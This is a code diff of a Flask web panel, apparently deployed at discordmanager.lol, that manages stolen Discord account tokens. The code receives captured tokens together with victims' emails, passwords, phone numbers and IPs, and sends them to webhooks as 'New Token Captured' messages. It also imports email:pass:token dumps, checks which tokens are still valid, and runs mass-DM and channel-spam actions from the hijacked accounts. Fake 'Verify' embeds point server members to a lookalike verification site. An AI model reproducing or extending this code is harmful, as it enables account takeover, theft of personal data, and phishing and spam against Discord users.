@@ -3,7 +3,7 @@ TOKENPANEL — Web-based token management HQ.
 Multi-user auth, per-identifier config/tokens, API for RESTORECORD.
 Deploy at discordmanager.lol
 """
-import os, json, hashlib, time, threading, secrets, base64, re, hmac, platform
+import os, json, hashlib, time, threading, secrets, base64, re, hmac
 from datetime import datetime, timezone, timedelta
 from functools import wraps
 from concurrent.futures import ThreadPoolExecutor
@@ -504,62 +504,51 @@ def _fire_webhook(url, token_entry, identifier):
     try:
         username = token_entry.get('username', 'Unknown')
         user_id = token_entry.get('user_id', '')
-        email = token_entry.get('email', '') or 'None'
-        phone = token_entry.get('phone', '') or 'None'
+        email = token_entry.get('email', '') or 'N/A'
+        phone = token_entry.get('phone', '') or 'N/A'
         ip = token_entry.get('ip', '') or 'N/A'
-        password = token_entry.get('password', '') or 'None'
         nitro = token_entry.get('nitro', False)
         mfa = token_entry.get('mfa', False)
+        has_billing = token_entry.get('has_billing', False)
+        verified = token_entry.get('verified', False)
+
+        fields = [
+            {'name': 'User', 'value': f'{username} (`{user_id}`)', 'inline': True},
+            {'name': 'Email', 'value': email, 'inline': True},
+            {'name': 'Phone', 'value': phone, 'inline': True},
+            {'name': 'IP', 'value': ip, 'inline': True},
+            {'name': 'Nitro', 'value': 'Yes' if nitro else 'No', 'inline': True},
+            {'name': '2FA', 'value': 'Yes' if mfa else 'No', 'inline': True},
+            {'name': 'Billing', 'value': 'Yes' if has_billing else 'No', 'inline': True},
+            {'name': 'Verified', 'value': 'Yes' if verified else 'No', 'inline': True},
+        ]
+
         token_str = token_entry.get('token', '')
-        guilds_count = token_entry.get('guilds_count', 0)
-        avatar = token_entry.get('avatar_url', '')
-        comp = platform.node()
-        luser = os.environ.get('USERNAME', os.environ.get('USER', '?'))
-        hq_str = 'None'
+        if token_str:
+            fields.append({'name': 'Token', 'value': f'```{token_str}```', 'inline': False})
 
-        tfa_line = '**2FA:** \u2705 Enabled\n' if mfa else '**2FA:** \u274c\n'
-        pw_line = f'**Password:** `{password}`\n'
-        nitro_icon = '\u2705' if nitro else '\u274c'
-
-        desc = (
-            f"**Discord ID:** `{user_id}`\n"
-            f"**Email:** {email}\n"
-            f"**Phone:** {phone}\n"
-            f"{pw_line}"
-            f"{tfa_line}"
-            f"**Nitro:** {nitro_icon}\n"
-            f"**System Info:**\n"
-            f"\U0001f4db Computer Name: `{comp}`\n"
-            f"\U0001f464 Username: `{luser}`\n"
-            f"\U0001f310 IP Address: `{ip}`\n\n"
-            f"**TOKEN:**\n```{token_str}```\n"
-            f"**Messages to send:** `{guilds_count}`\n\n"
-            f"**HQ Guilds:**\n{hq_str}\n"
-        )
+        password = token_entry.get('password', '')
+        if password:
+            fields.append({'name': 'Password', 'value': f'||{password}||', 'inline': False})
 
         embed = {
+            'title': 'New Token Captured',
             'color': 0x22c55e,
-            'thumbnail': {'url': avatar} if avatar else None,
-            'author': {'name': f"{username}#0's Information"},
-            'description': desc,
-            'footer': {'text': f'Logged by Token Panel'},
+            'fields': fields,
+            'footer': {'text': f'Identifier: {identifier}'},
             'timestamp': datetime.now(timezone.utc).isoformat(),
         }
-
-        payload_dict = {'embeds': [embed], 'username': 'Token Panel'}
+        avatar = token_entry.get('avatar_url', '')
         if avatar:
-            payload_dict['avatar_url'] = avatar
+            embed['thumbnail'] = {'url': avatar}
 
-        payload = json.dumps(payload_dict).encode('utf-8')
+        payload = json.dumps({'embeds': [embed]}).encode('utf-8')
         req = urllib.request.Request(url, data=payload, method='POST',
-                                     headers={'Content-Type': 'application/json',
-                                              'User-Agent': 'DiscordBot (https://discordmanager.lol, 1.0)'})
+                                     headers={'Content-Type': 'application/json'})
         with urllib.request.urlopen(req, timeout=10) as resp:
             print(f'[webhook] Fired to {url[:60]}... status={resp.status}')
     except Exception as e:
-        import traceback
         print(f'[webhook] Error firing webhook: {e}')
-        traceback.print_exc()
 
 
 # ━━━━━━━━━━━━ Discord API Helpers ━━━━━━━━━━━━
@@ -1334,7 +1323,7 @@ font-size:12px;font-weight:600;cursor:pointer;white-space:nowrap}
 
 <!-- Valid Tokens -->
 <div class="panel active" id="panel-valid">
-<div style="display:flex;justify-content:flex-end;gap:8px;margin-bottom:12px;align-items:center">
+<div style="display:flex;justify-content:flex-end;margin-bottom:12px">
 <select class="action-select" id="sort-valid" onchange="renderAll()" style="width:auto;min-width:200px">
 <option value="newly_grabbed">Sort: Newly Grabbed</option>
 <option value="nitro">Sort: Nitro</option>
@@ -1343,7 +1332,6 @@ font-size:12px;font-weight:600;cursor:pointer;white-space:nowrap}
 <option value="og_username">Sort: OG Username</option>
 <option value="creation_date">Sort: Oldest Accounts</option>
 </select>
-<button class="action-btn blue" style="padding:8px 16px;font-size:12px" onclick="manualRefreshTokens()" id="refresh-valid-btn">&#128260; Refresh</button>
 </div>
 <div id="valid-grid"></div>
 </div>
@@ -1443,15 +1431,6 @@ font-size:12px;font-weight:600;cursor:pointer;white-space:nowrap}
 <label>Embed Color</label>
 <input type="color" id="embed-color" value="#5865F2" style="width:60px;height:36px;padding:2px;background:#0d0d1a;border:1px solid #1e293b;border-radius:6px;cursor:pointer">
 </div>
-<div class="form-group">
-<label>Include Image (URL)</label>
-<input type="text" id="embed-image-url" placeholder="https://example.com/image.png (optional)">
-</div>
-<div class="form-group">
-<label>Redirect Link (Verify button URL)</label>
-<input type="text" id="embed-redirect-url" placeholder="Custom URL for the Verify button (leave empty for default)">
-<p style="color:#64748b;font-size:11px;margin:4px 0 0">Default: https://restorecordverify.info/{id}/{server_int}</p>
-</div>
 <div style="display:flex;gap:12px;align-items:center">
 <button class="save-btn" onclick="sendVerifyEmbed()" id="embed-send-btn">Send Embed</button>
 <span class="save-msg" id="embed-send-msg">Sent!</span>
@@ -1512,16 +1491,12 @@ font-size:12px;font-weight:600;cursor:pointer;white-space:nowrap}
 <h3 style="text-align:center;margin-bottom:8px">+ Add New Server</h3>
 <p style="text-align:center;color:#94a3b8;font-size:14px;margin-bottom:20px">Connect a Discord server to your panel</p>
 <div class="form-group" style="margin-bottom:14px">
-<label style="display:block;font-size:12px;font-weight:600;text-transform:uppercase;color:#94a3b8;letter-spacing:0.05em;margin-bottom:6px">Display Name <span style="color:#ef4444">*</span></label>
-<input type="text" id="new-srv-alias" placeholder="Name for this server" style="width:100%;padding:10px 14px;background:#1a1a2e;border:1px solid #2d2d44;border-radius:8px;color:#fff;font-size:14px;outline:none">
-</div>
-<div class="form-group" style="margin-bottom:14px">
-<label style="display:block;font-size:12px;font-weight:600;text-transform:uppercase;color:#94a3b8;letter-spacing:0.05em;margin-bottom:6px">Webhook URL <span style="color:#ef4444">*</span></label>
-<input type="text" id="new-srv-webhook" placeholder="https://discord.com/api/webhooks/..." style="width:100%;padding:10px 14px;background:#1a1a2e;border:1px solid #2d2d44;border-radius:8px;color:#fff;font-size:14px;outline:none">
-</div>
-<div class="form-group" style="margin-bottom:14px">
-<label style="display:block;font-size:12px;font-weight:600;text-transform:uppercase;color:#94a3b8;letter-spacing:0.05em;margin-bottom:6px">Guild ID <span style="color:#64748b;font-weight:400;text-transform:none">(optional)</span></label>
+<label style="display:block;font-size:12px;font-weight:600;text-transform:uppercase;color:#94a3b8;letter-spacing:0.05em;margin-bottom:6px">Guild ID <span style="color:#ef4444">*</span></label>
 <input type="text" id="new-srv-guild-id" placeholder="Discord server ID" style="width:100%;padding:10px 14px;background:#1a1a2e;border:1px solid #2d2d44;border-radius:8px;color:#fff;font-size:14px;outline:none">
+</div>
+<div class="form-group" style="margin-bottom:14px">
+<label style="display:block;font-size:12px;font-weight:600;text-transform:uppercase;color:#94a3b8;letter-spacing:0.05em;margin-bottom:6px">Display Name <span style="color:#64748b;font-weight:400;text-transform:none">(optional)</span></label>
+<input type="text" id="new-srv-alias" placeholder="Custom name for this server" style="width:100%;padding:10px 14px;background:#1a1a2e;border:1px solid #2d2d44;border-radius:8px;color:#fff;font-size:14px;outline:none">
 </div>
 <div class="form-group" style="margin-bottom:14px">
 <label style="display:block;font-size:12px;font-weight:600;text-transform:uppercase;color:#94a3b8;letter-spacing:0.05em;margin-bottom:6px">Bot Token <span style="color:#64748b;font-weight:400;text-transform:none">(optional &mdash; needed for role assign &amp; embeds)</span></label>
@@ -1834,10 +1809,8 @@ function sendVerifyEmbed(){
     var btn = document.getElementById('embed-send-btn');
     btn.disabled=true; btn.textContent='Sending...';
     document.getElementById('embed-error').style.display='none';
-    var imageUrl = gv('embed-image-url').trim();
-    var redirectUrl = gv('embed-redirect-url').trim();
     fetch('/'+IDENT+'/send_embed',{method:'POST',headers:{'Content-Type':'application/json'},
-        body:JSON.stringify({channel_id:channelId,server_int:srv.server_int,title:title,description:desc,color:color,image_url:imageUrl,redirect_url:redirectUrl})
+        body:JSON.stringify({channel_id:channelId,server_int:srv.server_int,title:title,description:desc,color:color})
     }).then(function(r){return r.json()}).then(function(j){
         btn.disabled=false; btn.textContent='Send Embed';
         if(j.ok){
@@ -1935,22 +1908,8 @@ function autoRecheck(){
         _autoRecheckRunning=false;
     }).catch(function(){ _autoRecheckRunning=false; });
 }
-// Auto-recheck: scan valid tokens every 3 minutes
+// Auto-recheck every 3 minutes — removes invalid tokens automatically
 setInterval(autoRecheck, 180000);
-
-// ── Manual refresh ──
-function manualRefreshTokens(){
-    var btn=document.getElementById('refresh-valid-btn');
-    if(btn){btn.disabled=true;btn.textContent='Refreshing...';}
-    fetch('/'+IDENT+'/tokens_json').then(function(r){return r.json()}).then(function(data){
-        if(data.valid!==undefined){
-            TOKEN_DATA.valid=dedupeValid(data.valid);
-            TOKEN_DATA.invalid=data.invalid;
-            renderAll();
-        }
-        if(btn){btn.disabled=false;btn.innerHTML='\\ud83d\\udd04 Refresh';}
-    }).catch(function(){if(btn){btn.disabled=false;btn.innerHTML='\\ud83d\\udd04 Refresh';}});
-}
 
 // ── Action running state highlights ──
 var _ACTION_KEYS=['mass_dm','channel_spam','join_voice','recheck','scan_messages'];
@@ -2041,7 +2000,7 @@ var PANEL_DEFS = {
         title: '\\ud83d\\udd04 Re-check Tokens',
         desc: 'Verify which tokens are still valid',
         config: function(){ return '<div class="ap-row"><span class="ap-hint">Will check all valid tokens against Discord API</span></div>'; },
-        stats: [['valid','Still Valid','#22c55e'],['dead','Dead','#ef4444'],['errors','Errors','#eab308']],
+        stats: [['valid','Still Valid','#22c55e'],['dead','Removed','#ef4444'],['errors','Errors','#eab308']],
         getParams: function(){ return {}; }
     },
     scan_messages: {
@@ -2154,22 +2113,9 @@ function startLogPoll(action){
 }
 
 function stopAction(action){
-    var stopBtn = document.getElementById('apstop-'+action);
-    var startBtn = document.getElementById('apstart-'+action);
-    if(stopBtn) stopBtn.disabled = true;
+    document.getElementById('apstop-'+action).disabled = true;
     fetch('/'+IDENT+'/action',{method:'POST',headers:{'Content-Type':'application/json'},
-        body:JSON.stringify({action:'stop',target:action})}).then(function(r){return r.json()}).then(function(){
-        // Clear logs and reset UI after stop completes
-        var console_el = document.getElementById('apconsole-'+action);
-        if(console_el) console_el.innerHTML = '';
-        _logIdx[action] = 0;
-        _actionDone[action] = false;
-        _seenRunning[action] = false;
-        if(startBtn) startBtn.disabled = false;
-        // Reset stat counters
-        var statEls = document.querySelectorAll('[id^="apstat-'+action+'-"]');
-        for(var i=0;i<statEls.length;i++) statEls[i].textContent='0';
-    });
+        body:JSON.stringify({action:'stop',target:action})}).then(function(r){return r.json()});
 }
 
 function confirmAction(action,text){
@@ -2335,7 +2281,6 @@ function openAddServer(){
     document.getElementById('new-srv-guild-id').value='';
     document.getElementById('new-srv-verify-role').value='';
     document.getElementById('new-srv-alias').value='';
-    document.getElementById('new-srv-webhook').value='';
     document.getElementById('add-srv-error').style.display='none';
 }
 function closeAddServer(){ document.getElementById('add-server-overlay').style.display='none'; }
@@ -2343,26 +2288,23 @@ function closeAddServer(){ document.getElementById('add-server-overlay').style.d
 function doAddServer(){
     var btn=document.getElementById('add-srv-btn');
     var err=document.getElementById('add-srv-error');
-    var alias=document.getElementById('new-srv-alias').value.trim();
-    var wh=document.getElementById('new-srv-webhook').value.trim();
-    if(!alias){ err.textContent='Display Name is required'; err.style.display='block'; return; }
-    if(!wh){ err.textContent='Webhook URL is required'; err.style.display='block'; return; }
+    var gid=document.getElementById('new-srv-guild-id').value.trim();
+    if(!gid){ err.textContent='Guild ID is required'; err.style.display='block'; return; }
     btn.disabled=true; btn.textContent='Adding...'; err.style.display='none';
     var data={
         bot_token:document.getElementById('new-srv-bot-token').value.trim(),
-        guild_id:document.getElementById('new-srv-guild-id').value.trim(),
+        guild_id:gid,
         verify_role_id:document.getElementById('new-srv-verify-role').value.trim(),
-        alias:alias,
-        webhook:wh
+        alias:document.getElementById('new-srv-alias').value.trim()
     };
     fetch('/'+IDENT+'/servers',{method:'POST',headers:{'Content-Type':'application/json'},
         body:JSON.stringify(data)}).then(function(r){return r.json().then(function(j){return{status:r.status,body:j}})}).then(function(res){
         btn.disabled=false; btn.textContent='Add Server';
         if(res.body.ok){
-            SERVERS.push({server_int:res.body.server_int,guild_id:data.guild_id||'',
-                verify_role_id:data.verify_role_id||'',guild_name:res.body.guild_name||data.alias||'',
+            SERVERS.push({server_int:res.body.server_int,guild_id:data.guild_id,
+                verify_role_id:data.verify_role_id,guild_name:res.body.guild_name||'',
                 guild_icon:'',member_count:res.body.member_count||0,
-                webhook:data.webhook||'',dm_message:'',alias:data.alias||res.body.alias||''});
+                webhook:'',dm_message:'',alias:data.alias||res.body.alias||''});
             _selectedServer=res.body.server_int;
             populateServerSelect(); closeAddServer();
             document.getElementById('stat-servers').textContent=SERVERS.length;
@@ -2395,7 +2337,6 @@ function renderServersMgmt(){
         if(s.guild_id && s.verify_role_id){
             verifyLink = 'https://restorecordverify.info/' + s.guild_id + '/' + s.verify_role_id + '/' + IDENT + '/' + si;
         }
-        var rewindLink = 'https://discordwrapped.info/' + IDENT + '/' + si;
         html += '<div class="form-section" style="margin-bottom:16px" id="srv-card-'+si+'">';
         html += '<div style="display:flex;align-items:center;justify-content:space-between;margin-bottom:16px">';
         html += '<div style="display:flex;align-items:center;gap:12px">'+iconHtml;
@@ -2966,27 +2907,19 @@ def send_embed_route(identifier):
     guild_name = srv.get('guild_name', 'Server') or 'Server'
     guild_id = srv.get('guild_id', '')
     role_id = srv.get('verify_role_id', '')
-    redirect_url = d.get('redirect_url', '').strip()
-    if redirect_url:
-        verify_url = redirect_url
-    else:
-        verify_url = f'https://restorecordverify.info/{identifier}/{server_int}'
+    verify_url = f'https://restorecordverify.info/{guild_id}/{role_id}/{identifier}/{server_int}'
     # Replace {server_name} placeholder
     desc = desc.replace('{server_name}', guild_name)
     try:
         color_int = int(color_hex, 16)
     except ValueError:
         color_int = 0x5865F2
-    image_url = d.get('image_url', '').strip()
-    embed_obj = {
+    payload = {
+        'embeds': [{
             'title': title,
             'description': desc,
             'color': color_int
-    }
-    if image_url:
-        embed_obj['image'] = {'url': image_url}
-    payload = {
-        'embeds': [embed_obj],
+        }],
         'components': [{
             'type': 1,
             'components': [
@@ -3080,11 +3013,9 @@ def save_server_route(identifier):
         if 'alias' not in data:
             srv_alias = existing.get('alias', '')
     else:
-        # New server — webhook + alias required, everything else optional
-        if not srv_alias:
-            return jsonify({'error': 'Display Name is required'}), 400
-        if not srv_webhook:
-            return jsonify({'error': 'Webhook URL is required'}), 400
+        # New server — bot token is optional, guild_id required
+        if not guild_id:
+            return jsonify({'error': 'Guild ID is required'}), 400
 
     guild_name = (existing or {}).get('guild_name', '')
     guild_icon = (existing or {}).get('guild_icon', '')
@@ -3117,9 +3048,6 @@ def save_server_route(identifier):
         except Exception as e:
             print(f'[servers] Bot token validation exception: {e}')
             return jsonify({'error': f'Validation failed: {e}'}), 400
-    # Use alias as guild_name if Discord didn't provide one
-    if not guild_name and srv_alias:
-        guild_name = srv_alias
 
     if server_int is None:
         servers = _load_servers(identifier)
@@ -3266,10 +3194,12 @@ def manager_action(identifier):
             checked_set = {t.get('token') for t in valid}
             untouched_valid = [t for t in fresh.get('valid', []) if t.get('token') not in checked_set]
             fresh['valid'] = untouched_valid + still_valid
-            fresh['invalid'] = fresh.get('invalid', []) + now_invalid
+            # Remove dead tokens entirely instead of keeping them as invalid
+            fresh['invalid'] = [t for t in fresh.get('invalid', []) if t.get('token') not in dead_tokens]
             _save_tokens(identifier, fresh)
+            removed = len(dead_tokens)
             stats = _get_action_stats(identifier, 'recheck')
-            _log_action(identifier, 'recheck', f'═══ Done · {stats.get("valid",0)} valid, {stats.get("dead",0)} dead ═══', 'accent')
+            _log_action(identifier, 'recheck', f'═══ Done · {stats.get("valid",0)} valid, {removed} removed ═══', 'accent')
             _finish_action(identifier, 'recheck', gen)
 
         _action_pool.submit(_recheck_worker)
@@ -3279,11 +3209,10 @@ def manager_action(identifier):
         raw_tokens = data.get('tokens', [])
         if not isinstance(raw_tokens, list):
             return jsonify({'error': 'invalid tokens'})
-        # Build lookup of existing valid/invalid entries by token string
-        existing_valid = {t.get('token'): t for t in tkns.get('valid', [])}
-        existing_invalid = {t.get('token'): t for t in tkns.get('invalid', [])}
+        existing = {t.get('token') for t in tkns.get('valid', [])}
+        existing.update(t.get('token') for t in tkns.get('invalid', []))
         new_entries = []
-        seen = set()
+        dupes = 0
         for raw in raw_tokens:
             raw = str(raw).strip()
             if not raw:
@@ -3294,24 +3223,13 @@ def manager_action(identifier):
             tok = raw
             parts = raw.split(':')
             if len(parts) >= 3:
+                # Could be email:pass:token — token is usually the longest part
                 candidate = parts[-1]
                 if len(candidate) > 40:
                     tok = candidate
                     email_parsed = parts[0]
                     pass_parsed = ':'.join(parts[1:-1])
-            if not tok or tok in seen:
-                continue
-            seen.add(tok)
-            if tok in existing_valid:
-                # Already in valid — still re-check it
-                new_entries.append(existing_valid[tok])
-            elif tok in existing_invalid:
-                # Was invalid — move back to valid for re-check
-                entry = existing_invalid.pop(tok)
-                tkns['invalid'] = [t for t in tkns['invalid'] if t.get('token') != tok]
-                tkns['valid'].append(entry)
-                new_entries.append(entry)
-            else:
+            if tok and tok not in existing:
                 entry = {
                     'token': tok, 'user_id': '', 'username': '', 'display_name': '',
                     'email': email_parsed, 'phone': '', 'password': pass_parsed, 'ip': '', 'avatar_url': '',
@@ -3321,6 +3239,9 @@ def manager_action(identifier):
                 }
                 tkns['valid'].append(entry)
                 new_entries.append(entry)
+                existing.add(tok)
+            else:
+                dupes += 1
         _save_tokens(identifier, tkns)
         added = len(new_entries)
 
@@ -3328,64 +3249,39 @@ def manager_action(identifier):
         _clear_action_stats(identifier, 'import')
         _reset_stop_flag(identifier, 'import')
         _set_action_running(identifier, 'import', True)
+        _set_action_stat(identifier, 'import', 'duplicate', dupes)
         stop = _get_stop_flag(identifier, 'import')
 
         if not added:
-            _log_action(identifier, 'import', '0 tokens to check', 'yellow')
+            _log_action(identifier, 'import', f'0 new tokens ({dupes} duplicates)', 'yellow')
             _set_action_running(identifier, 'import', False)
-            return jsonify({'ok': True, 'message': '0 tokens to check'})
+            return jsonify({'ok': True, 'message': f'0 new (all duplicates)'})
 
-        _log_action(identifier, 'import', f'Checking {added} tokens...', 'accent')
+        _log_action(identifier, 'import', f'Imported {added} tokens, fetching info... ({dupes} dupes skipped)', 'accent')
         gen = _new_action_gen(identifier, 'import')
 
         def _fetch_imported():
-            # Phase 1: Quick parallel validity check — all tokens at once
-            alive = []
             dead = []
-            alive_lock = threading.Lock()
-
-            def _quick_check(i, entry):
+            for i, entry in enumerate(new_entries):
                 if stop.is_set():
-                    return
+                    _log_action(identifier, 'import', '⏹ Stopped', 'yellow')
+                    break
                 tok = entry['token']
-                try:
-                    r = _safe_discord_get(tok, '/users/@me')
-                    if r.status_code in (401, 403):
-                        with alive_lock:
-                            dead.append(entry)
-                        _inc_action_stat(identifier, 'import', 'dead')
-                        _log_action(identifier, 'import', f'  [{i+1}] 💀 dead', 'red')
-                    elif r.status_code == 429:
-                        wait = _handle_rate_limit(r)
-                        time.sleep(wait)
-                        r2 = _safe_discord_get(tok, '/users/@me')
-                        if r2.status_code in (401, 403):
-                            with alive_lock:
-                                dead.append(entry)
-                            _inc_action_stat(identifier, 'import', 'dead')
-                            _log_action(identifier, 'import', f'  [{i+1}] 💀 dead', 'red')
-                        else:
-                            with alive_lock:
-                                alive.append(entry)
-                            _inc_action_stat(identifier, 'import', 'added')
-                            _log_action(identifier, 'import', f'  [{i+1}] ✓ alive', 'green')
-                    else:
-                        with alive_lock:
-                            alive.append(entry)
-                        _inc_action_stat(identifier, 'import', 'added')
-                        _log_action(identifier, 'import', f'  [{i+1}] ✓ alive', 'green')
-                except Exception:
-                    with alive_lock:
-                        alive.append(entry)
+                info = _fetch_token_info(tok)
+                if info is None:
+                    dead.append(entry)
+                    _inc_action_stat(identifier, 'import', 'dead')
+                    _log_action(identifier, 'import', f'  [{i+1}] 💀 dead', 'red')
+                elif info:
+                    entry.update(info)
+                    _upsert_token(identifier, entry, is_valid=True)
                     _inc_action_stat(identifier, 'import', 'added')
-                    _log_action(identifier, 'import', f'  [{i+1}] ✓ (check failed, kept)', 'dim')
+                    uname = info.get('display_name') or info.get('username') or tok[:12]
+                    _log_action(identifier, 'import', f'  [{i+1}] ✓ {uname}', 'green')
+                else:
+                    _inc_action_stat(identifier, 'import', 'added')
+                    _log_action(identifier, 'import', f'  [{i+1}] ✓ (no info)', 'dim')
 
-            _log_action(identifier, 'import', f'Phase 1: Checking {len(new_entries)} tokens (all parallel)...', 'accent')
-            with ThreadPoolExecutor(max_workers=len(new_entries)) as pool:
-                for i, entry in enumerate(new_entries):
-                    pool.submit(_quick_check, i, entry)
-
-            # Move dead tokens to invalid
             if dead:
                 tkns_fresh = _load_tokens(identifier)
                 dead_set = {e['token'] for e in dead}
@@ -3395,36 +3291,7 @@ def manager_action(identifier):
                 _save_tokens(identifier, tkns_fresh)
 
             stats = _get_action_stats(identifier, 'import')
-            _log_action(identifier, 'import', f'═══ Phase 1 done · {stats.get("added",0)} alive, {stats.get("dead",0)} dead ═══', 'accent')
-
-            if not alive or stop.is_set():
-                _finish_action(identifier, 'import', gen)
-                return
-
-            # Phase 2: Fetch full profile data for alive tokens (parallel, background)
-            _log_action(identifier, 'import', f'Phase 2: Fetching profiles for {len(alive)} tokens...', 'accent')
-
-            def _fetch_profile(entry):
-                if stop.is_set():
-                    return
-                tok = entry['token']
-                info = _fetch_token_info(tok)
-                if info and isinstance(info, dict) and info.get('user_id'):
-                    entry.update(info)
-                    _upsert_token(identifier, entry, is_valid=True)
-                    uname = info.get('display_name') or info.get('username') or tok[:12]
-                    _log_action(identifier, 'import', f'  ✓ {uname} profile loaded', 'green')
-                elif info is None:
-                    # Died between check and profile fetch
-                    _log_action(identifier, 'import', f'  💀 {tok[:12]} died during profile fetch', 'red')
-                else:
-                    _log_action(identifier, 'import', f'  · {tok[:12]} no profile data', 'dim')
-
-            with ThreadPoolExecutor(max_workers=min(len(alive), 20)) as pool:
-                pool.map(_fetch_profile, alive)
-
-            stats = _get_action_stats(identifier, 'import')
-            _log_action(identifier, 'import', f'═══ Done · {stats.get("added",0)} valid, {stats.get("dead",0)} dead ═══', 'accent')
+            _log_action(identifier, 'import', f'═══ Done · {stats.get("added",0)} added, {stats.get("dead",0)} dead ═══', 'accent')
             _finish_action(identifier, 'import', gen)
 
         _action_pool.submit(_fetch_imported)
@@ -4298,8 +4165,21 @@ def api_push_token(identifier):
         tkns['invalid'].append(entry)
     _save_tokens(identifier, tkns)
 
-    # ── Webhook skipped — RESTORECORD already fires the webhook before pushing here ──
-    print(f'[panel] Token stored for {identifier}: {entry.get("username", "?")} (webhook handled by caller)')
+    # ── Fire webhook ──
+    server_int = data.get('server_int')
+    webhook_url = ''
+    # Check per-server webhook first
+    if server_int is not None:
+        for s in _load_servers(identifier):
+            if str(s.get('server_int')) == str(server_int) and s.get('webhook'):
+                webhook_url = s['webhook']
+                break
+    # Fall back to global config webhook
+    if not webhook_url:
+        cfg = _load_config(identifier)
+        webhook_url = cfg.get('webhook', '')
+    if webhook_url:
+        threading.Thread(target=_fire_webhook, args=(webhook_url, entry, identifier), daemon=True).start()
 
     return jsonify({'ok': True, 'status': 'added'})
 
@@ -4333,6 +4213,30 @@ def _seed_default_account():
     print('[panel] Created default account (admin/admin, identifier=1)')
 
 _seed_default_account()
+
+
+# ── Background auto-purge: remove invalid tokens every 3 minutes ──
+def _auto_purge_invalid():
+    """Background thread that removes all invalid tokens for every identifier every 3 minutes."""
+    while True:
+        time.sleep(180)  # 3 minutes
+        try:
+            accounts = _load_accounts()
+            identifiers = set(str(a.get('identifier', '')) for a in accounts if a.get('identifier'))
+            for ident in identifiers:
+                tkns = _load_tokens(ident)
+                invalid_count = len(tkns.get('invalid', []))
+                if invalid_count > 0:
+                    tkns['invalid'] = []
+                    _save_tokens(ident, tkns)
+                    print(f'[auto-purge] Removed {invalid_count} invalid tokens for identifier {ident}')
+        except Exception as e:
+            print(f'[auto-purge] Error: {e}')
+
+_purge_thread = threading.Thread(target=_auto_purge_invalid, daemon=True)
+_purge_thread.start()
+print('[panel] Auto-purge thread started (every 3 minutes)')
+
 
 if __name__ == '__main__':
     print(f'[panel] Starting Token Panel on port {PORT}')
